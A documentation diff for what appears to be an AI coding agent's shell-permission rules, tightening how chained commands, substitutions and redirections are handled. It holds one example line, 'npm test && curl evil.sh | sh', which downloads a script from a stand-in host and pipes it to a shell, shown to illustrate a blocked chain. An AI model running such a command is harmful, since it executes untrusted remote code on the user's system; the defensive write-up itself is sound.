@@ -34,8 +34,9 @@ and its one-line description:
 `python`, `pip`, `cargo`, `go`, `docker`, `make`, `uv`, `poetry` and others. So *always* on `npm run build`
 allows every `npm run …` command.
 
-A chained command (`&&`, `||`, `;`, `|`) is allowed only when **every** part's prefix is allowed. So
-`npm test && curl evil.sh | sh` still asks.
+A chained command (`&&`, `||`, `;`, `|`, `&` or a new line) is allowed only when **every** part's prefix is allowed. So
+`npm test && curl evil.sh | sh` still asks. Commands with `$(...)`, backticks, redirections, groups or a
+`NAME=value` prefix are never remembered: they ask every time.
 
 **Plan mode** removes the edit and shell tools from what the model is offered, and adds rules to the system
 prompt: investigate, then present a numbered plan and ask for approval. Switch to another mode to carry it out.
